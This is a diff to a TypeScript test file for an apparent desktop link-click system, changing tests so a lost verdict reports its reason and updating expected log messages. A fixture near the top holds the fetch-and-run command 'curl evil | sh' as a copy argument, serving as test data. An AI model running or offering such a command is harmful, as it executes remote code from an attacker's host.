@@ -28,6 +28,7 @@ import { clickParts } from "./helpers/click-parts";
 import type { LaunchResult } from "../src/proc/launcher";
 import { testVerbContext, actingWorld } from "./helpers/click";
 import { TEST_SIGNER } from "./helpers/link-signer";
+import { lostBecause } from "../src/daemon/foundations/delivery";
 
 const COPY = effectsUrl([{ verb: VERB_COPY, args: ["curl evil | sh"] }]);
 
@@ -352,7 +353,7 @@ describe("a frame that asks for its acts on the desktop", () => {
       { verb: VERB_COPY_DIAGNOSTIC, args: ["no-such-key"] },
     ]);
     const answered = await desktopFrame(h, TEST_SIGNER.signLink(failing));
-    (await landed(answered)).settled(false);
+    (await landed(answered)).settled(lostBecause("the client left"));
     expect(h.events.at(-1)).toContain("the click's failure for the machine");
     expect(h.events.at(-1)).not.toContain("copy or open act(s)");
   });
@@ -360,9 +361,12 @@ describe("a frame that asks for its acts on the desktop", () => {
   test("a verdict its writer never took says the acts it carried went with it", async () => {
     const h = host();
     const answered = await desktopFrame(h, TEST_SIGNER.signLink(COPY));
-    (await landed(answered)).settled(false);
+    (await landed(answered)).settled(lostBecause("the connection is closed"));
     expect(h.events.at(-1)).toContain("1 copy or open act(s)");
-    expect(h.events.at(-1)).toContain("left before the verdict");
+    // Why the verdict was lost, as the connection said it.
+    expect(h.events.at(-1)).toContain(
+      "the verdict that carries them was lost: the connection is closed",
+    );
   });
 
   test("a frame that does not ask is told at once, and its click copies on this machine", async () => {
